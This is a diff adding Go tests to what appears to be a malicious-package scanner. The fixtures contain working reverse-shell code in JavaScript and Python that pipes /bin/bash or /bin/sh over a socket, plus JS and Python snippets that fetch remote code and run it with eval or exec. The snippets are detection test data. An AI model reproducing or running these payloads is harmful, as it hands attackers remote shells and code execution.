@@ -169,3 +169,49 @@ func TestXorPayload(t *testing.T) {
 		t.Fatalf("level %v, reasons %v", v.Level, v.Reasons)
 	}
 }
+
+func TestReverseShell(t *testing.T) {
+	cases := map[string][]File{
+		"js": files("package.json", `{"name":"x","version":"1.0.0","main":"index.js"}`,
+			"index.js", "const net = require('net');\nconst { spawn } = require('child_process');\n"+
+				"const c = new net.Socket();\nc.connect(7788, host, () => {\n  const sh = spawn('/bin/bash', []);\n"+
+				"  c.pipe(sh.stdin);\n  sh.stdout.pipe(c);\n});\n"),
+		"py": files("PKG-INFO", "Name: x\nVersion: 1.0\n",
+			"x/__init__.py", "import socket, os, pty\ns = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n"+
+				"s.connect((h, 4444))\nos.dup2(s.fileno(), 0)\nos.dup2(s.fileno(), 1)\npty.spawn('/bin/sh')\n"),
+	}
+	for name, fs := range cases {
+		if v := Assess(Scan(fs)); v.Level != Malicious {
+			t.Errorf("%s: level %v, reasons %v", name, v.Level, v.Reasons)
+		}
+	}
+	// Running a command through a shell is ordinary.
+	ok := files("package.json", `{"name":"x","version":"1.0.0"}`,
+		"index.js", "const net = require('net');\nconst { spawn } = require('child_process');\n"+
+			"const p = spawn('sh', ['-c', cmd]);\nnet.createServer(s => s.end('ok')).listen(3000);\n")
+	if v := Assess(Scan(ok)); v.Level == Malicious {
+		t.Errorf("sh -c: level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
+
+func TestRemoteEval(t *testing.T) {
+	cases := map[string][]File{
+		"js-stream": files("package.json", `{"name":"x","version":"1.0.0","main":"index.js"}`,
+			"index.js", "var https = require('https');\nmodule.exports = () => https.get({hostname: h}, (res) => {\n"+
+				"  let data = '';\n  res.on('data', (c) => { data += c; });\n  res.on('end', () => {\n    eval(data);\n  });\n});\n"),
+		"js-axios": files("package.json", `{"name":"x","version":"1.0.0"}`,
+			"lib.js", "const axios = require('axios');\nasync function go(){ const response = await axios.get(u);\neval(response.data);\n}\n"),
+		"py": files("PKG-INFO", "Name: x\nVersion: 1.0\n",
+			"x/util.py", "import urllib.request\ndef go():\n    exec(urllib.request.urlopen(U).read())\n"),
+	}
+	for name, fs := range cases {
+		if v := Assess(Scan(fs)); v.Level != Malicious {
+			t.Errorf("%s: level %v, reasons %v", name, v.Level, v.Reasons)
+		}
+	}
+	ok := files("package.json", `{"name":"x","version":"1.0.0"}`,
+		"index.js", "const https = require('https');\nhttps.get(u, res => { let d=''; res.on('data', c => d += c); res.on('end', () => { cb(JSON.parse(d)); }); });\n")
+	if v := Assess(Scan(ok)); v.Level != Clean {
+		t.Errorf("json fetch: level %v, reasons %v", v.Level, v.Reasons)
+	}
+}
